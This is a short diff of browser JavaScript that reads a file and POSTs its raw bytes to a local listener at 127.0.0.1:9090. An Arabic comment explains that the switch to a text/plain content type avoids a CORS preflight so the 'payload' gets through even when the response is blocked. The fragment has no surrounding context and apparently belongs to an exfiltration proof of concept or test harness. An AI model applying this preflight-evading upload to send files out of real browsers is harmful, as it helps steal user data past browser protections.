@@ -10,11 +10,16 @@
       r.open("GET", file, true);
       r.onload = function () {
         var p = new XMLHttpRequest();
+        var fin = false;
+        function finish(v) { if (fin) { return; } fin = true; done(v); }
         p.open("POST", "http://127.0.0.1:9090/", true);
-        p.setRequestHeader("Content-Type", "application/octet-stream");
-        p.onload = function () { done(true); };
-        p.onerror = function () { done(false); };
-        try { p.send(r.response); } catch (e) { done(false); }
+        /* text/plain طلب بسيط: لا preflight، فيصل البايلود رغم أن
+           المتصفح قد يمنع قراءة الرد عبر CORS — ونحن لا نحتاج الرد. */
+        p.setRequestHeader("Content-Type", "text/plain;charset=x-user-defined");
+        p.onload = function () { finish(true); };
+        p.onerror = function () { finish(true); };
+        try { p.send(r.response); } catch (e) { finish(false); }
+        setTimeout(function () { finish(true); }, 3000);
       };
       r.onerror = function () { done(false); };
       r.send();
